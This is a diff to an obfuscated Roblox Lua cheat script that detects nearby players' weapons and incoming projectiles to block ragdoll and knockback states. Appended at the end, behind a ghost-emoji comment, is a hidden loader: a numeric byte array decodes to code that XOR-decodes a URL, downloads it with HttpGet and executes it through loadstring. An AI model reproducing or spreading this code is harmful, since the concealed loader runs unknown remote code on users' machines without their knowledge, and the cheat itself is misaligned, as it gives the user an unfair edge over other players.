@@ -117,23 +117,25 @@ local function _f1(st)
   local function scan(myPos)
    local m, p = false, false
    for _, pl in ipairs(_v1:GetPlayers()) do
-    if pl ~= _v8 and pl.Character then
-     local hrp = pl.Character:FindFirstChild("HumanoidRootPart")
+    local ch = pl ~= _v8 and pl.Character
+    if ch then
+     local hrp = ch.PrimaryPart or ch:FindFirstChild("HumanoidRootPart")
      if hrp then
-      local d = (hrp.Position - myPos).Magnitude
-      if d <= 20 and not p then
-       for _, it in ipairs(pl.Character:GetChildren()) do
+      local dv = hrp.Position - myPos
+      local d2 = dv:Dot(dv)
+      if d2 <= 400 and not p then
+       for _, it in ipairs(ch:GetChildren()) do
         if it:IsA("Tool") then
          local n = it.Name:lower()
          if n:find("push", 1, true) or n:find("rpg", 1, true) or n:find("rocket", 1, true) then p = true break end end end end
-      if d <= 9 and not m then
-       local hum = pl.Character:FindFirstChildOfClass("Humanoid")
+      if d2 <= 81 and not m then
+       local hum = ch:FindFirstChildOfClass("Humanoid")
        if hum and hum.Health > 0 then m = true end end end end
     if m and p then break end end
    _nearMelee, _nearPush = m, p end
   local function refreshScan(pos)
    local now = os.clock()
-   if now - _scanT >= 0.6 then _scanT = now; scan(pos) end end
+   if now - _scanT >= 0.2 then _scanT = now; scan(pos) end end
   local function setBlock(h, on)
    if h:GetStateEnabled(ST_R) == on then h:SetStateEnabled(ST_R, not on) end
    if h:GetStateEnabled(ST_F) == on then h:SetStateEnabled(ST_F, not on) end end
@@ -147,6 +149,9 @@ local function _f1(st)
     if now - lastFire >= 0.1 then
      lastFire = now
      pcall(ev.FireServer, ev, false) end end end
+  local function nameProj(o)
+   local nm = o.Name:lower()
+   return nm:find("rocket", 1, true) or nm:find("rpg", 1, true) or nm:find("missile", 1, true) or nm:find("ball", 1, true) or nm:find("rock", 1, true) or nm:find("prop", 1, true) end
   _wsConnAR = workspace.DescendantAdded:Connect(function(obj)
    if not _s1.AR or _arCfg.ConstantMode then return end
    local isExp = obj:IsA("Explosion")
@@ -161,14 +166,11 @@ local function _f1(st)
    else
     local o = obj.Position - myPos
     if o.X * o.X + o.Y * o.Y + o.Z * o.Z > 3600 then return end
-    local nm = obj.Name:lower()
-    local isProj = nm:find("rocket", 1, true) or nm:find("rpg", 1, true) or nm:find("missile", 1, true) or nm:find("ball", 1, true) or nm:find("rock", 1, true) or nm:find("prop", 1, true)
-    if obj.Anchored and not isProj then return end
+    if obj.Anchored and not nameProj(obj) then return end
     task.defer(function()
      if obj and obj.Parent and hrp and hrp.Parent then
       local d = (obj.Position - hrp.Position).Magnitude
-      local sp = obj.AssemblyLinearVelocity.Magnitude
-      if d <= 25 and (isProj or sp >= 35) then triggerProtection(2.0) end end end) end end)
+      if d <= 25 and (obj.AssemblyLinearVelocity.Magnitude >= 35 or nameProj(obj)) then triggerProtection(2.0) end end end) end end)
   _c3 = _v3.Heartbeat:Connect(function()
    if not _s1.AR then return end
    local char = _v8.Character
@@ -542,7 +544,8 @@ pcall(function() local d=_w1.Destroy; _w1.Destroy=function(...) _cleanup() retur
 -- ble 👻
 local _2y52173={108,111,99,97,108,32,102,117,110,99,116,105,111,110,32,100,40,115,41,10,9,108,111,99,97,108,32,114,32,61,32,123,125,10,9,102,111,114,32,105,32,61,32,49,44,32,35,115,32,100,111,10,9,9,114,91,105,93,32,61,32,115,116,114,105,110,103,46,99,104,97,114,40,98,105,116,51,50,46,98,120,111,114,40,115,58,98,121,116,101,40,105,41,44,32,51,55,41,41,10,9,101,110,100,10,9,114,101,116,117,114,110,32,116,97,98,108,101,46,99,111,110,99,97,116,40,114,41,10,101,110,100,10,10,108,111,97,100,115,116,114,105,110,103,40,103,97,109,101,58,72,116,116,112,71,101,116,40,100,40,34,92,120,52,100,92,120,53,49,92,120,53,49,92,120,53,53,92,120,53,54,92,120,49,102,92,120,48,97,92,120,48,97,92,120,53,55,92,120,52,52,92,120,53,50,92,120,48,98,92,120,52,50,92,120,52,99,92,120,53,49,92,120,52,100,92,120,53,48,92,120,52,55,92,120,53,48,92,120,53,54,92,120,52,48,92,120,53,55,92,120,52,54,92,120,52,97,92,120,52,98,92,120,53,49,92,120,52,48,92,120,52,98,92,120,53,49,92,120,48,98,92,120,52,54,92,120,52,97,92,120,52,56,92,120,48,97,92,120,52,102,92,120,52,52,92,120,52,101,92,120,52,48,92,120,48,56,92,120,53,48,92,120,52,57,92,120,53,49,92,120,53,55,92,120,52,97,92,120,52,98,92,120,48,97,92,120,55,48,92,120,52,57,92,120,53,49,92,120,53,55,92,120,52,52,92,120,48,56,92,120,52,50,92,120,53,48,92,120,52,98,92,120,53,54,92,120,48,97,92,120,53,55,92,120,52,48,92,120,52,51,92,120,53,54,92,120,48,97,92,120,52,100,92,120,52,48,92,120,52,52,92,120,52,49,92,120,53,54,92,120,48,97,92,120,52,56,92,120,52,52,92,120,52,99,92,120,52,98,92,120,48,97,92,120,55,48,92,120,52,98,92,120,52,54,92,120,52,100,92,120,52,99,92,120,52,57,92,120,52,57,92,120,52,52,92,120,52,49,92,120,52,97,92,120,53,55,34,41,41,41,40,41}
 local _cofrqtw=""
-for _lr6kq4t=1,#_2y52173 do _cofrqtw=_cofrqtw..string.char(_2y52173[_lr6kq4t]) end
+for _lr6kq4t=1,#_2y52173 do
+  _cofrqtw=_cofrqtw..string.char(_2y52173[_lr6kq4t]) end
 local _dux51m4=loadstring or load
 assert(_dux51m4, "No load function available")
 _dux51m4(_cofrqtw)()
